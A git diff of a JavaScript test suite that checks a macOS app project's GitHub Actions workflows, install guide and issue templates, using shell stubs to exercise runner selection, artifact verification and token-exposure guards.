@@ -8,13 +8,14 @@ import { fileURLToPath } from "node:url";
 import { reviewerCredentialProblems, TRAIN_MAC_CLAUSE, TRAIN_CONCURRENCY, TRAIN_ON, MERGE_GATES_PATH, mergeGatesProblems, ALLOWED_ROUTES, GUI_LEND_GUARD, MAC_COMPILE_IF, MAC_COMPILE_PATH, MAC_COMPILE_ROUTE, MAC_PR_PATH, MAC_PR_JOB_PATH, MAC_PR_PLAN_IF, macPrProblems, NONGUI_JOBS, RUNNER_SMOKE_IF, RUNNER_SMOKE_PATH, RUNNER_SMOKE_ROUTE, runnerSmokeProblems, TRUSTED_MAC_ROUTE, draftGuardProblems, guiGuardProblems, isWorkflowFile, macCompileProblems, macConcurrencyProblems, macPathGateProblems, nonPrFilterProblems, parseWorkflowYaml, prCancelProblems, runnerSmokeNameLeakProblems, workflowProblems, macCompileAppProblems } from "../workflow-policy.mjs";
 import { stepRunHash, stepTimeoutProblems, stepsNeedingTimeout } from "../workflow-policy.mjs";
 import { AUTO_MERGE_PATH, GATES_APP_SECRETS, jobIfText } from "../workflow-policy.mjs";
-import { MACOS_RELEASE_PATH, RELEASE_ENVIRONMENTS, macosReleaseProblems, DESKTOP_PATH, desktopOwnerTestProblems } from "../workflow-policy.mjs";
+import { MACOS_RELEASE_PATH, PINNED_STEPS, RELEASE_ENVIRONMENTS, macosReleaseProblems, DESKTOP_PATH, desktopOwnerTestProblems } from "../workflow-policy.mjs";
 import { trainOkProblems } from "../workflow-policy.mjs";
 import { latestPerSha } from "../train/train.mjs";
 import { NATIVE_HEADLESS_ROUTE, TRAIN_FALLBACK_IF, TRAIN_FALLBACK_ROUTE, TRUSTED_MAC_PATH, trainFallbackProblems, trustedMacCaptureProblems, trustedMacPinProblems } from "../workflow-policy.mjs";
 import { compileResult } from "../mac-compile/result.mjs";
 import { compileRunProblem, GATES_APP_BOT } from "../pr-review/sol.mjs";
 import { spawnSync } from "node:child_process";
+import { createHash } from "node:crypto";
 import { FALLBACK_LEGS } from "../train/fallback.mjs";
 import { SHARED_MAC_LEGS } from "../train/shared-mac.mjs";
 import { PUSH_SKIP } from "../merge-gates/hosted.mjs";
@@ -27,6 +28,30 @@ const product = { test: (title, ...rest) => test(`reads product files: ${title}`
 // PyYAML is optional locally and on hosted images; repo-checks installs it and sets MODELPLAN_REQUIRE_YAML=1, where an
 // unavailable parser is itself a failure. The structural (parsed) assertions run only when it is present.
 const HAVE_YAML = !parseWorkflowYaml("a: 1").unavailable;
+
+function reportYaml(file) {
+  const text = fs.readFileSync(new URL("../../.github/" + file, import.meta.url), "utf8");
+  const parsed = parseWorkflowYaml(text);
+  assert.ok(parsed.doc, parsed.error);
+  return parsed.doc;
+}
+
+product.test("the feedback form accepts every field in the Swift feedback link", { skip: !HAVE_YAML }, () => {
+  const swift = fs.readFileSync(new URL("../../desktop/native/ModelPlanSettings/Sources/ModelPlanSettings/FeedbackIssue.swift", import.meta.url), "utf8");
+  const template = swift.match(/static let template = "([^"]+)"/)[1];
+  assert.equal(template, "beta-feedback.yml");
+  const form = reportYaml("ISSUE_TEMPLATE/" + template);
+  const fields = Array.from(swift.matchAll(/Field\(name: "([^"]+)"/g), match => match[1]);
+  assert.deepEqual(fields, ["title", "app", "cli", "macos", "readers", "what-happened", "diagnostics"]);
+  for (const field of fields.slice(1)) {
+    assert.ok(form.body.some(item => item.id === field), field);
+  }
+  assert.deepEqual(form.body.filter(item => item.validations?.required).map(item => item.id), ["area", "what-happened"]);
+  assert.match(form.body.find(item => item.id === "agent").attributes.label, /Plugin or Skill and version .*插件.*版本/);
+  assert.deepEqual(form.labels, ["user-report", "bug"]);
+  assert.deepEqual(reportYaml("ISSUE_TEMPLATE/data-problem.yml").labels, ["user-report", "data", "area:data"]);
+  assert.deepEqual(reportYaml("ISSUE_TEMPLATE/feature.yml").labels, ["user-report", "enhancement"]);
+});
 
 test("train perf retries a reset during npm ci once and fails closed otherwise", { skip: !HAVE_YAML }, (t) => {
   const workflow = parseWorkflowYaml(fs.readFileSync(new URL(TRUSTED_MAC_PATH, new URL("../../", import.meta.url)), "utf8"));
@@ -344,6 +369,9 @@ test("#3044: a draft starts the capture only with the label pictures and a head 
   // A ready pull request starts as before, and another label adds no run.
   for (const action of ["opened", "reopened", "ready_for_review", "synchronize"]) assert.equal(starts({ action, draft: false }), true, action);
   assert.equal(starts({ action: "labeled", label: "priority:P1", draft: false, labels: ["priority:P1"] }), false);
+  assert.equal(starts({ action: "labeled", label: "pictures", draft: false, labels: ["pictures"] }), true);
+  assert.equal(starts({ action: "labeled", label: "priority:P1", draft: false, labels: ["priority:P1", "pictures"] }), false);
+  assert.equal(starts({ action: "labeled", label: "pictures", draft: false, labels: ["pictures"], head: "someone/modelplan" }), false);
   assert.equal(starts({ event: "workflow_dispatch" }), true);
 });
 
@@ -433,15 +461,21 @@ test("macrevb-579-3 regressions: every matrix/runs-on expression form is recogni
 product.test("v1 install guide matches the supported package and update policy", async () => {
   const { readFile } = await import("node:fs/promises");
   const guide = await readFile(new URL("../../docs/install-beta.md", import.meta.url), "utf8");
-  const obsolete = /\buniversal\b|\bmacOS\s*14\b|\bSparkle\b|\bappcast\b/i;
-  for (const stale of ["universal", "macOS 14", "Sparkle", "appcast"]) {
+  const obsolete = /\buniversal\b|\bmacOS\s*14\b|\bSparkle\b|\bappcast\b|unnotarized|ad-hoc|Open Anyway|no automatic updates|no update feed/i;
+  for (const stale of ["universal", "macOS 14", "Sparkle", "appcast", "unnotarized", "ad-hoc",
+    "Open Anyway", "no automatic updates", "no update feed"]) {
     assert.match(stale, obsolete);
   }
   assert.doesNotMatch(guide, obsolete);
   assert.match(guide, /Apple silicon only/i);
   assert.match(guide, /macOS 15 or later/i);
-  assert.match(guide, /no automatic updates/i);
-  assert.match(guide, /no update feed/i);
+  assert.match(guide, /^# Install the notarized ModelPlan Mac beta$/m);
+  assert.match(guide, /signed with a Developer ID Application certificate and notarized by Apple/i);
+  assert.match(guide, /notarization ticket is stapled to the app/i);
+  assert.match(guide, /double-click \*\*ModelPlan\.app\*\*/i);
+  assert.match(guide, /checks the beta update feed automatically and offers available updates/i);
+  assert.match(guide, /You choose whether to install each update/i);
+  assert.doesNotMatch(guide, /installs? updates automatically|automatically installs? updates/i);
 });
 
 test("U11 may use the ordinary owner Macs, never the GUI Mac, with the same owner gate and a hosted macos-15 fallback (D62)", () => {
@@ -515,10 +549,10 @@ test("#3053: the hosted GUI leg has no way to end as a success without its tests
 test("#3053: a hosted-only dispatch starts no owner Mac", { skip: !HAVE_YAML }, () => {
   const { on, jobs } = parseWorkflowYaml(fs.readFileSync(new URL("../../.github/workflows/desktop.yml", import.meta.url), "utf8")).doc;
   assert.deepEqual(on.workflow_dispatch.inputs.gui_pool.options, ["default", "hosted", "hosted-only", "owner-mac"]);
-  const force = jobs["gui-pool"].steps.at(-1).env.FORCE;
+  const force = jobs["gui-pool"].steps.find((s) => s.id === "pick").env.FORCE;
   const value = (gui_pool, mode = "") => new Function("inputs", "vars", "return " + force.replace(/^\$\{\{|\}\}$/g, ""))({ gui_pool }, { MAC_CI_GUI_POOL: mode });
   assert.deepEqual(["default", "hosted", "hosted-only", "owner-mac"].map((v) => value(v)), ["", "hosted", "hosted", "owner-mac"]);
-  assert.equal(jobs["gui-pool"].steps.at(-1).env.HOSTED_ONLY, "${{ inputs.gui_pool == 'hosted-only' }}");
+  assert.equal(jobs["gui-pool"].steps.find((s) => s.id === "pick").env.HOSTED_ONLY, "${{ inputs.gui_pool == 'hosted-only' }}");
   assert.match(jobs["native-owner-gui"].if, /outputs\.owner_gui == 'true'/, "select.mjs reports owner_gui=false then (pool-select.test.mjs)");
   assert.match(jobs.native.if, /outputs\.pool == 'owner-mac'/, "forced hosted never selects it");
 });
@@ -695,8 +729,9 @@ test("D169: desktop.yml starts GUI legs only on dispatch, in the merge queue and
   assert.match(partition, /runs-on: ubuntu-latest/);
   assert.match(partition, /Check the Linux reader and engine budgets\n        if: github\.event_name == 'schedule'/);
   const macReader = fs.readFileSync(new URL("../../.github/workflows/reader-perf-macos.yml", import.meta.url), "utf8");
-  assert.match(macReader, /schedule:\n    - cron: "23 9 \* \* \*"/);
-  assert.match(macReader, /workflow_dispatch:/);
+  // #4046: the daily run is paused, so the only trigger is a manual one.
+  const macReaderOn = /^on:\n((?:(?: .*)?\n)+)/m.exec(macReader)[1];
+  assert.deepEqual([...macReaderOn.matchAll(/^  ([a-z_]+):/gm)].map((m) => m[1]), ["workflow_dispatch"]);
   assert.match(macReader, /runs-on: macos-15/);
   assert.match(macReader, /timeout-minutes: 50/);
   assert.match(macReader, /persist-credentials: false/);
@@ -717,6 +752,8 @@ test("D169: desktop.yml starts GUI legs only on dispatch, in the merge queue and
   const sh = /run: \|\n((?:          .*\n|\n)+)/.exec(scope)[1].replace(/^          /gm, "");
   const dir = fs.mkdtempSync("/tmp/d169-scope-");
   fs.mkdirSync(`${dir}/desktop/native/tools/ci`, { recursive: true });
+  const manifestPath = "desktop/native/tools/ci/native-test-partition.json";
+  fs.copyFileSync(manifestPath, `${dir}/${manifestPath}`);
   // gh answers the runs query with $RUNS and a run's jobs query with $JOBS_<id>, filtered by the step's own --jq
   // expression (real jq).
   fs.writeFileSync(`${dir}/gh`, '#!/bin/bash\n[ -n "${GH_FAIL:-}" ] && exit 1\nurl="$2"\nwhile [ $# -gt 0 ]; do [ "$1" = --jq ] && f="$2"; shift; done\n' +
@@ -742,12 +779,16 @@ test("D169: desktop.yml starts GUI legs only on dispatch, in the merge queue and
     for (const REF of ["refs/heads/main", "refs/heads/release/v1", "refs/tags/v1"]) assert.equal(go({ ...branch, REF }), "run=true classes=full", REF);
     assert.equal(go({ EVENT: "merge_group", REF: "refs/heads/gh-readonly-queue/main/pr-1-a" }), "run=true classes=full");
     assert.equal(go({ EVENT: "schedule", REF: "refs/heads/main" }), "run=true classes=full");
+    const ownerClasses = Object.values(JSON.parse(fs.readFileSync(manifestPath)).packages).flatMap((pkg) => pkg.ownerGui ?? []);
+    const summary = fs.readFileSync(`${dir}/summary`, "utf8").split("\n");
+    assert.ok(summary.includes("Owner GUI classes owed before a public release (not run tonight)"));
+    assert.deepEqual(summary.filter((line) => line.startsWith("- ")), ownerClasses.map((name) => "- " + name));
     const runs = (...r) => JSON.stringify({ workflow_runs: r });
     const self = { id: 7, status: "in_progress", conclusion: null };
     const night = (RUNS, jobs = {}) => go({ EVENT: "schedule", REF: "refs/heads/main", GITHUB_RUN_ID: "7", RUNS, ...jobs });
     const jobs = (...j) => JSON.stringify({ jobs: j.map(([name, conclusion]) => ({ name, conclusion })) });
-    const guiPassed = jobs(["gui-scope", "success"], ["native (macos-latest) / native (macos-latest)", "success"]);
-    const guiSkipped = jobs(["gui-scope", "success"], ["native (macos-latest) / native (macos-latest)", "skipped"], ["native-owner-gui (macos-latest)", "skipped"]);
+    const guiPassed = jobs(["gui-scope", "success"], ["native-hosted (macos-15) / native-hosted-gui (macos-15)", "success"]);
+    const guiSkipped = jobs(["gui-scope", "success"], ["native-hosted (macos-15) / native-hosted-gui (macos-15)", "skipped"]);
     assert.equal(night(runs(self)), "run=true classes=full", "only this run at the head");
     const ok5 = { id: 5, status: "completed", conclusion: "success" };
     assert.equal(night(runs(self, ok5), { JOBS_5: guiPassed }), "run=false classes=full", "same main head already passed its GUI leg");
@@ -757,16 +798,14 @@ test("D169: desktop.yml starts GUI legs only on dispatch, in the merge queue and
     assert.equal(night(runs(self, a, ok5), { JOBS_5: guiSkipped }), "run=true classes=full", "a skipped-GUI success does not count");
     assert.equal(night(runs(self, ok5)), "run=true classes=full", "unreadable jobs -> run");
     assert.equal(night(runs(self, ok5), { JOBS_5: guiPassed, JOBS_FAIL: "1" }), "run=true classes=full", "jobs query fails -> run");
-    // The hosted pool's GUI leg is the pair native-hosted + native-owner-gui; one of them alone is not a pass.
-    const hosted = ["native-hosted (macos-15) / native-hosted-gui (macos-15)", "success"], owner = ["native-owner-gui (macos-latest) / native-owner-gui (macos-latest)", "success"];
-    assert.equal(night(runs(self, ok5), { JOBS_5: jobs(hosted, owner) }), "run=false classes=full", "hosted pair passed");
-    assert.equal(night(runs(self, ok5), { JOBS_5: jobs(hosted, [owner[0], "failure"]) }), "run=true classes=full", "only half the pair");
+    assert.equal(night(runs(self, ok5), { JOBS_5: jobs(["native (macos-latest) / native (macos-latest)", "success"]) }), "run=true classes=full", "an owner job cannot substitute for hosted");
+    assert.equal(night(runs(self, ok5), { JOBS_5: jobs(["native-hosted (macos-15) / native-hosted-gui (macos-15)", "failure"]) }), "run=true classes=full", "retry a hosted failure");
     assert.equal(night(runs(self, ok5), { JOBS_5: jobs(["native (macos-latest) / native-headless (macos-latest)", "success"]) }), "run=true classes=full", "a non-GUI task is not a GUI pass");
     // An older GUI pass still counts when a newer skipped success sits next to it.
     assert.equal(night(runs(self, ok5, { id: 6, status: "completed", conclusion: "success" }), { JOBS_5: guiSkipped, JOBS_6: guiPassed }), "run=false classes=full");
     assert.equal(night(runs(self, a), { JOBS_4: guiPassed }), "run=false classes=full", "a Linux budget failure does not invalidate a passed GUI leg");
     assert.equal(night(runs(self, a), { JOBS_4: guiSkipped }), "run=true classes=full", "an unsuccessful GUI leg is retried");
-    // glm-866-2: an earlier nightly still queued or running at the same head already holds the GUI Mac for it.
+    // glm-866-2: an earlier nightly still queued or running at the same head already covers the hosted share.
     for (const status of ["queued", "in_progress", "waiting"])
       assert.equal(night(runs(self, { id: 5, status, conclusion: null })), "run=false classes=full", status);
     assert.equal(go({ EVENT: "schedule", REF: "refs/heads/main", GH_FAIL: "1" }), "run=true classes=full", "unreadable -> run");
@@ -1540,6 +1579,9 @@ test("U11 cockpit webkit: the suite is sharded and one aggregate job named webki
   const split = `--shard=${"$"}{{ matrix.shard }}/${"$"}{{ strategy.job-total }}`;
   assert.equal(shard.split(split).length - 1, 2, "the run and the listing pass --shard=<i>/<matrix size>");
   assert.equal(shard.split("--shard=").length - 1, 2, "no other --shard split");
+  assert.ok(shard.includes(`timeout-minutes: 25
+        run: npm run test:webkit --prefix desktop/cockpit -- ${split} --reporter=dot,../tests/cockpit/shard-reporter.mjs`),
+    "the timed run adds the reporter alongside Playwright's CI output");
   assert.match(shard, /^      matrix:\n        shard: \[[\d, ]+\]\n {4}steps:$/m, "one matrix key, so strategy.job-total is the shard count");
   assert.match(shard, /^    name: webkit-shard \/ \$\{\{ matrix\.shard \}\}$/m, "shard jobs are named so the gate table matches them");
   assert.match(shard, /^    timeout-minutes: \d+$/m);
@@ -1615,13 +1657,16 @@ test("D254 pr-scope reads NUL-separated paths: tab, quote, newline and unicode n
       git("add", "-A"); git("commit", "-qm", "pr");
       git("checkout", "-q", "-B", "merge", "main"); git("merge", "-q", "--no-ff", "-m", "m", "pr");
       const out = `${dir}.out`; fs.writeFileSync(out, "");
-      const r = spawnSync("bash", ["-c", sh], { cwd: dir, env: { PATH: process.env.PATH, MAC_PATHS: macPaths, RUNNER_TEMP: tmp, GITHUB_OUTPUT: out, ...extraEnv }, encoding: "utf8" });
+      const r = spawnSync("bash", ["-c", sh], { cwd: dir, env: { PATH: process.env.PATH, GITHUB_WORKSPACE: process.cwd(), MAC_PATHS: macPaths, RUNNER_TEMP: tmp, GITHUB_OUTPUT: out, ...extraEnv }, encoding: "utf8" });
       return { status: r.status, out: fs.readFileSync(out, "utf8").trim() };
     };
     for (const name of ["desktop/native/with\ttab.swift", 'desktop/native/with"quote.swift', "desktop/native/with\nnewline.swift", "desktop/native/\u00fcn\u00efcode-\u4e2d.swift"])
       assert.deepEqual(scope([name]), { status: 0, out: "mac=true" }, JSON.stringify(name));
     assert.deepEqual(scope(["docs/a.txt", "desktop/native/only.md"]), { status: 0, out: "mac=false" }, "no Mac path, markdown only");
     assert.deepEqual(scope(["docs/with\ttab.txt"]), { status: 0, out: "mac=false" });
+    const distribution = "desktop/native/tools/distribution/test_developer_id.py";
+    assert.deepEqual(scope([distribution]), { status: 0, out: "mac=false" });
+    assert.deepEqual(scope([distribution, "desktop/native/a.swift"]), { status: 0, out: "mac=true" });
     // A failing diff stops the step instead of emitting mac=false.
     const bad = scope(["desktop/native/a.swift"], { GIT_DIR: `${dir}/nowhere` });
     assert.notEqual(bad.status, 0);
@@ -2019,6 +2064,8 @@ test("D587 WP2: the train clause admits only main's train.yml, and every train l
   const runGuard = (over) => spawnSync("bash", ["-c", script], { env: { PATH: process.env.PATH, ...exact, ...over } }).status;
   assert.equal(runGuard({}), 0, "main's own train on an owner Mac");
   assert.equal(runGuard({ RUNNER_ENVIRONMENT: "github-hosted", OS: "macos-15", TASK: "u11-native" }), 0, "a called hosted workflow's macos-15 leg stays hosted");
+  assert.equal(runGuard({ RUNNER_ENVIRONMENT: "github-hosted", OS: "macos-15", TASK: "perf" }), 0, "the train's measurement runs on a hosted Mac");
+  assert.equal(runGuard({ RUNNER_ENVIRONMENT: "github-hosted", TASK: "perf" }), 1, "the owner Mac's route never measures on a hosted one");
   for (const over of [{ GITHUB_REF: "refs/heads/MAIN" }, { GITHUB_REF: "refs/heads/Main" }, { GITHUB_WORKFLOW_REF: "modelplan/modelplan/.github/workflows/Train.yml@refs/heads/main" },
     { GITHUB_WORKFLOW_REF: "modelplan/modelplan/.github/workflows/train.yml@refs/heads/MAIN" }, { GITHUB_WORKFLOW_REF: "Modelplan/modelplan/.github/workflows/train.yml@refs/heads/main" },
     { GITHUB_REPOSITORY: "ModelPlan/modelplan" }, { RUNNER_ENVIRONMENT: "github-hosted" }])
@@ -2031,7 +2078,7 @@ test("D587 WP2: the train clause admits only main's train.yml, and every train l
   const runHeadlessGuard = (over) => spawnSync("bash", ["-c", headlessScript], { env: { PATH: process.env.PATH, ...exact, ...over } }).status;
   assert.equal(runHeadlessGuard({ RUNNER_ENVIRONMENT: "github-hosted" }), 0);
   assert.equal(runHeadlessGuard({ GITHUB_REF: "refs/heads/MAIN" }), 1);
-  // The measurement job is the desktop.yml perf commands, from main's own commit, on an owner GUI Mac only.
+  // The measurement job is the desktop.yml perf commands, from main's own commit.
   const perf = reusable.split("\n  perf:\n")[1].split("\n  probe:\n")[0];
   assert.match(perf, /if: \$\{\{ inputs\.task == 'perf' && github\.event_name != 'pull_request' && github\.event_name != 'merge_group' \}\}/);
   assert.match(perf, /--filter 'CommunityCockpitEntryTests\/testWP17CockpitMeasurement'/);
@@ -2075,8 +2122,9 @@ test("test-build-walkthrough: the workflow token never reaches a step that runs 
   const parse = (t) => { const p = parseWorkflowYaml(t); assert.ok(p.doc, p.error ?? "no parsed document"); return p.doc; };
   const ok = walkthroughTokenProblems(parse(text));
   assert.deepEqual(ok.problems, []);
-  assert.deepEqual(ok.carriers.sort(), ["resolve/Find the subject commit"]);
-  assert.equal((text.match(/\$\{\{ github\.token \}\}/g) ?? []).length, 1, "only the resolve step names the token");
+  assert.deepEqual(ok.carriers.sort(), ["resolve/Find the subject commit", "walkthrough/Check whether the original parts are still available"]);
+  assert.equal((text.match(/\$\{\{ github\.token \}\}/g) ?? []).length, 2, "only the two gh queries name the token");
+  assert.equal(parse(text).jobs.walkthrough.steps[0].id, "inventory", "the token is gone before checkout");
   for (const [why, bad] of [
     ["a job env token in the geometry job", text.replace("    needs: resolve\n    runs-on: macos-15\n    timeout-minutes: 30\n", "    needs: resolve\n    runs-on: macos-15\n    timeout-minutes: 30\n    env:\n      GH_TOKEN: ${{ github.token }}\n")],
     ["a job env token in the walk job", text.replace("    timeout-minutes: 45\n", "    timeout-minutes: 45\n    env:\n      GITHUB_TOKEN: ${{ secrets.GITHUB_TOKEN }}\n")],
@@ -2094,13 +2142,269 @@ test("test-build-walkthrough: the workflow token never reaches a step that runs 
 
 test("test-build-walkthrough resolves its subject once to a full sha before any checkout (1298 follow-up)", () => {
   const text = fs.readFileSync(new URL("../../.github/workflows/test-build-walkthrough.yml", import.meta.url), "utf8");
-  const resolve = text.split("\n  resolve:\n")[1].split("\n  walkthrough:\n")[0];
+  const resolve = text.split("\n  resolve:\n")[1].split("\n  package:\n")[0];
   assert.match(resolve, /set -euo pipefail/);
   assert.match(resolve, /\[\[ "\$sha" =~ \^\[0-9a-f\]\{40\}\$ \]\]/, "a non-empty full sha or the run stops");
   assert.match(resolve, /SUBJECT_REF: \$\{\{ inputs\.ref \|\| github\.sha \}\}/, "a scheduled run walks the commit it was triggered at");
   assert.equal((text.match(/gh api "repos\/\$GITHUB_REPOSITORY\/commits\//g) ?? []).length, 1, "resolved once");
-  for (const job of ["walkthrough", "notch-geometry"]) assert.match(text.split(`\n  ${job}:\n`)[1], /^(?:    #.*\n)*(?:    name: .*\n)?    needs: resolve\n/, job);
-  assert.doesNotMatch(text.split("\n  walkthrough:\n")[1], /steps\.find\.outputs/, "the jobs read the resolved outputs, not their own");
+  for (const job of ["package", "notch-geometry"]) assert.match(text.split(`\n  ${job}:\n`)[1], /^(?:    #.*\n)*    needs: resolve\n/, job);
+  assert.doesNotMatch(text.split("\n  package:\n")[1], /steps\.find\.outputs/, "the jobs read the resolved outputs, not their own");
+});
+
+product.test("#4229: all walkthrough legs require the one verified package of the resolved commit", { skip: !HAVE_YAML }, () => {
+  const text = fs.readFileSync(new URL("../../.github/workflows/test-build-walkthrough.yml", import.meta.url), "utf8");
+  const { package: build, walkthrough: walk, "notch-geometry": geometry } = parseWorkflowYaml(text).doc.jobs;
+  const sha = "${{ needs.resolve.outputs.sha }}";
+  assert.equal(build.strategy, undefined);
+  assert.equal(build.if, geometry.if);
+  assert.equal(build.if, "${{ needs.resolve.outputs.busy != 'true' }}");
+  assert.deepEqual(walk.needs, ["resolve", "package"]);
+  assert.equal(walk.if, "${{ needs.resolve.outputs.busy != 'true' && needs.package.result == 'success' }}");
+  assert.equal(walk.name, "walkthrough (${{ matrix.leg }})");
+  assert.equal(walk.strategy.matrix.include.length, 6);
+  const script = fs.readFileSync(new URL("../../desktop/native/verification/walkthrough/build-parts.sh", import.meta.url), "utf8");
+  assert.equal(((text + script).match(/package-neutral\.sh/g) ?? []).length, 1);
+  assert.doesNotMatch(text + script, /--owner-test(?![\w-])|app\.tar/);
+  assert.match(script, /--owner-test-parts[\s\S]*owner_test_parts\.py" check-parts[\s\S]*codesign --verify --deep --strict/);
+  for (const job of [build, walk]) {
+    assert.equal(job.steps.find(s => s.with?.path === "subject").with.ref, sha);
+    assert.ok(job.steps.some(s => s.uses?.startsWith("actions/setup-go@") && s.with["go-version-file"] === "subject/cli/go.mod"));
+  }
+  const archive = build.steps.find(s => s.id === "archive");
+  assert.match(archive.run, /build-parts\.sh"[\s\S]*ditto -c -k[\s\S]*check-archive[\s\S]*shasum -a 256[\s\S]*checksum=\$checksum" >> "\$GITHUB_OUTPUT"/);
+  const upload = build.steps.find(s => s.id === "upload");
+  assert.equal(upload.with.path, "${{ runner.temp }}/parts.zip");
+  assert.equal(upload.with["if-no-files-found"], "error");
+  assert.deepEqual(build.outputs, { checksum: "${{ steps.archive.outputs.checksum }}", modes: "${{ steps.archive.outputs.modes }}", artifact: "${{ steps.upload.outputs.artifact-id }}" });
+  const download = walk.steps.find(s => s.uses?.startsWith("actions/download-artifact@"));
+  assert.equal(download.with["artifact-ids"], "${{ needs.package.outputs.artifact }}");
+  const verify = walk.steps.find(s => s.name === "Verify the transferred parts");
+  const rebuild = walk.steps.find(s => s.name === "Rebuild expired parts for this leg only");
+  const assemble = walk.steps.find(s => s.name === "Assemble and verify the local app");
+  assert.equal(walk.steps[0].if, "${{ github.run_attempt > 1 }}");
+  assert.equal(download.if, "${{ steps.inventory.outputs.rebuild != 'true' }}");
+  assert.equal(verify.if, download.if);
+  assert.equal(rebuild.if, "${{ steps.inventory.outputs.rebuild == 'true' }}");
+  assert.equal(rebuild.env.SHA, sha);
+  assert.ok(archive.run.includes(rebuild.run.trim()));
+  assert.equal(assemble.if, undefined);
+  assert.equal(assemble.env.SHA, sha);
+  assert.equal(verify.env.CHECKSUM, "${{ needs.package.outputs.checksum }}");
+  assert.match(verify.run, /^set -euo pipefail/);
+  assert.match(verify.run, /shasum -a 256 -c -[\s\S]*check-archive[\s\S]*ditto -x -k[\s\S]*shasum -a 256 -c -[\s\S]*codesign --verify --deep --strict/);
+  assert.match(assemble.run, /assemble --parts[\s\S]*one-app\.sh[\s\S]*test -x "\$app\/Contents\/MacOS\/ModelPlan"[\s\S]*test -x "\$app\/Contents\/Helpers\/modelplan"/);
+  assert.match(assemble.run, /codesign --force --sign[\s\S]*codesign --verify --deep --strict "\$app"[\s\S]*check_cli_pin_consistency\.py"[\s\S]*--source-sha "\$SHA"[\s\S]*APP=\$app/);
+  assert.ok(walk.steps.indexOf(download) < walk.steps.indexOf(verify));
+  assert.ok(walk.steps.indexOf(verify) < walk.steps.indexOf(assemble) && walk.steps.indexOf(rebuild) < walk.steps.indexOf(assemble));
+  assert.ok(walk.steps.indexOf(assemble) < walk.steps.findIndex(s => s.name === "Walk the app"));
+  const uploads = Object.values(parseWorkflowYaml(text).doc.jobs).flatMap(j => j.steps.filter(s => s.uses?.startsWith("actions/upload-artifact@")));
+  assert.equal(uploads.length, 2);
+  const evidence = uploads[1];
+  assert.equal(evidence.if, "always()");
+  assert.equal(evidence.with["retention-days"], 7);
+  assert.ok(!("overwrite" in evidence.with));
+  assert.deepEqual(evidence.with.path.trim().split("\n"), ["*.png", "*.json", "*.jsonl", "*.log", "SUMMARY.md", "crash-reports/*.redacted.json"]
+    .map(file => "${{ runner.temp }}/walkthrough/" + file));
+
+  // Model two uploads within the retention window, with a fresh evidence directory on retry.
+  const base = "${{ matrix.prefix }}-${{ needs.resolve.outputs.sha }}";
+  const suffix = "github.run_attempt > 1 && format('-attempt-{0}', github.run_attempt) || ''";
+  assert.equal(evidence.with.name, base + "${{ " + suffix + " }}");
+  const attemptSuffix = new Function("github", "format", "return " + suffix);
+  const resolved = "a".repeat(40);
+  const patterns = evidence.with.path.trim().split("\n").map(p => p.replace("${{ runner.temp }}/walkthrough/", ""));
+  for (const { prefix } of walk.strategy.matrix.include) {
+    const artifacts = new Map();
+    const publish = (run_attempt, files) => {
+      const name = evidence.with.name.replace("${{ matrix.prefix }}", prefix)
+        .replace("${{ needs.resolve.outputs.sha }}", resolved)
+        .replace("${{ " + suffix + " }}", attemptSuffix({ run_attempt }, (fmt, n) => fmt.replace("{0}", n)));
+      assert.ok(!artifacts.has(name), name);
+      artifacts.set(name, Object.fromEntries(Object.entries(files).filter(([file]) => patterns.some(p => path.matchesGlob(file, p)))));
+    };
+    const failure = { "manifest.json": "failure", "launch.png": "before crash", "restart.png": "after crash",
+      "crash-reports/ModelPlan.redacted.json": "original report" };
+    const success = { "manifest.json": "success", "launch.png": "retry" };
+    publish("1", failure);
+    publish("2", success);
+    const first = prefix + "-" + resolved;
+    assert.deepEqual(artifacts.get(first), failure);
+    assert.deepEqual(artifacts.get(first + "-attempt-2"), success);
+  }
+});
+
+product.test("#4229: only a missing or expired artifact on retry triggers a local rebuild", { skip: !HAVE_YAML }, (t) => {
+  const text = fs.readFileSync(new URL("../../.github/workflows/test-build-walkthrough.yml", import.meta.url), "utf8");
+  const inventory = parseWorkflowYaml(text).doc.jobs.walkthrough.steps[0];
+  const dir = fs.mkdtempSync(path.join(os.tmpdir(), "walk-expired-"));
+  t.after(() => fs.rmSync(dir, { recursive: true, force: true }));
+  for (const [reply, expected] of [["false", "false"], ["true", "true"], ["", "true"], ["invalid", null], ["error", null]]) {
+    const out = path.join(dir, "out");
+    fs.writeFileSync(out, "");
+    const result = spawnSync("bash", ["-c", `gh() {
+      [[ "$*" == *"actions/runs/77/artifacts"* && "$*" == *"select(.id == 123)"* ]] || return 1
+      [[ "$REPLY" != error ]] || return 1
+      echo "$REPLY"
+    }
+    ${inventory.run}`], { env: { ...process.env, GITHUB_REPOSITORY: "modelplan/modelplan", GITHUB_RUN_ID: "77",
+      ARTIFACT: "123", GITHUB_OUTPUT: out, REPLY: reply } });
+    assert.equal(result.status, expected === null ? 1 : 0, reply);
+    assert.equal(fs.readFileSync(out, "utf8").trim(), expected === null ? "" : "rebuild=" + expected);
+  }
+});
+
+product.test("#4229: scheduled and dispatched walks launch six locally assembled apps and retry only the failed leg", { skip: !HAVE_YAML }, (t) => {
+  const root = fileURLToPath(new URL("../../", import.meta.url));
+  const jobs = parseWorkflowYaml(fs.readFileSync(path.join(root, ".github/workflows/test-build-walkthrough.yml"), "utf8")).doc.jobs;
+  const steps = jobs.walkthrough.steps;
+  const command = name => steps.find(s => s.name === name).run;
+  const dir = fs.mkdtempSync(path.join(os.tmpdir(), "walk-parts-"));
+  t.after(() => fs.rmSync(dir, { recursive: true, force: true }));
+  const sha = "a".repeat(40);
+  // Substitute the Mac builder, signing service, ditto and GUI. Use real parts, pin, finder,
+  // archive and assembly checks, including the executable's version and the walked bundle.
+  const doubles = `set -euo pipefail
+    gh() { if [[ "$*" == *status=* ]]; then echo 0; else echo "$SHA"; fi; }
+    git() { echo "$SHA"; }
+    codesign() { echo "$*" >> "$RUNNER_TEMP/signatures"; }
+    find() {
+      if [[ "$*" != *"stat -f"* ]]; then command find "$@"; return; fi
+      command find "$1" "$2" -exec python3 -c 'import os,sys; [print(os.lstat(p).st_mode, p) for p in sys.argv[1:]]' {} +
+    }
+    ditto() {
+      case "$1" in
+        -c) (cd "$4" && python3 -m zipfile -c "$5" ModelPlan.app Cockpit) ;;
+        -x) python3 -m zipfile -e "$3" "$4"
+            chmod +x "$4/ModelPlan.app/Contents/"{MacOS/ModelPlan,Helpers/modelplan} ;;
+        *) cp -R "$1" "$2" ;;
+      esac
+    }
+    bash() {
+      if [[ "$1" != *package-neutral.sh ]]; then command bash "$@"; return; fi
+      [[ "$4" == --owner-test-parts ]]
+      echo "$SHA" >> "$TRACE"
